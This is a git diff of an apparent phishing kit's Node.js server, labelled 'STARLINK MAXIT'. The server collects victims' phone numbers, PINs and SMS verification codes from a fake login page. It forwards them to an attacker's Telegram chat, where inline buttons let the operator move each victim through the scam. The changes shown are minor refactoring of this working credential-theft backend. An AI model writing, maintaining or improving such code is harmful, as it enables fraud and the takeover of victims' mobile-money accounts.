@@ -2,7 +2,7 @@ require('dotenv').config();
 const express = require('express');
 const crypto = require('crypto');
 const path = require('path');
-const axios = require('axios'); // Required for the auto-ping
+const axios = require('axios'); 
 const { bot, esc, safeSend } = require('./telegram');
 const db = require('./db');
 
@@ -12,11 +12,6 @@ app.use(express.static(path.join(__dirname, 'public')));
 
 // ✅ MATCHING YOUR .env FILE
 const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
-
-console.log("====================================");
-console.log("🤖 Bot Token Present:", !!process.env.TELEGRAM_BOT_TOKEN);
-console.log("💬 Chat ID Present:", !!CHAT_ID, CHAT_ID);
-console.log("====================================");
 
 const wrap = fn => (req, res) => fn(req, res).catch(err => {
   console.error("SERVER ERROR:", err);
@@ -31,7 +26,7 @@ app.post('/api/session', wrap(async (req, res) => {
   res.json({ sessionId });
 }));
 
-// Live Update (when they click a plan)
+// Live Update
 app.post('/api/send-telegram', wrap(async (req, res) => {
   const { message } = req.body;
   if (!message) return res.status(400).json({ error: 'Message required' });
@@ -48,12 +43,13 @@ app.post('/api/submit-login', wrap(async (req, res) => {
   
   await db.updateSession(sessionId, { page4: { plan, phone, pin }, status: 'pending_4' });
 
+  // Notice we do NOT escape sessionId. Only the user data is escaped.
   const msg = `🚨 *STARLINK MAXIT — NEW REQUEST* 🚨\n\n` +
               `*Plan Selected:* ${esc(plan)}\n\n` +
               `*— LOGIN DETAILS —*\n` +
               `*Phone:* ${esc(phone)}\n` +
               `*PIN:* \`${esc(pin)}\`\n\n` +
-              `Session: \`${sessionId || 'N/A'}\``;
+              `Session: \`${sessionId}\``;
 
   console.log("📤 Sending to Telegram with Inline Keyboard...");
   
@@ -81,7 +77,7 @@ app.post('/api/submit-sms', wrap(async (req, res) => {
               `*Phone:* ${esc(phone)}\n\n` +
               `*— SMS MESSAGE —*\n` +
               `\`\`\`\n${esc(code)}\n\`\`\`\n\n` +
-              `Session: \`${sessionId || 'N/A'}\``;
+              `Session: \`${sessionId}\``;
 
   console.log("📤 Sending SMS to Telegram with Inline Keyboard...");
   
@@ -134,8 +130,14 @@ bot.on('callback_query', async (query) => {
 
     const originalText = query.message.text;
     
-    await bot.editMessageText(`${originalText}\n\n————————————\n*STATUS:* ${action.label}`, {
-      chat_id: chatId, message_id: msgId, parse_mode: 'Markdown', reply_markup: { inline_keyboard: [] }
+    // Use HTML parsing for the edit to prevent any markdown escaping errors
+    const escapedOriginal = originalText.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+    
+    await bot.editMessageText(`${escapedOriginal}\n\n————————————\n<b>STATUS:</b> ${action.label}`, {
+      chat_id: chatId, 
+      message_id: msgId, 
+      parse_mode: 'HTML', 
+      reply_markup: { inline_keyboard: [] }
     });
     
     bot.answerCallbackQuery(query.id, { text: 'Status Updated!' });
@@ -146,7 +148,6 @@ bot.on('callback_query', async (query) => {
 });
 
 // ---------- KEEP ALIVE (PREVENT RENDER SLEEP) ----------
-// IMPORTANT: Replace 'https://your-app-name.onrender.com' with your actual Starlink Render URL
 const APP_URL = process.env.RENDER_EXTERNAL_URL || 'https://starlink-maxit.onrender.com';
 
 setInterval(async () => {
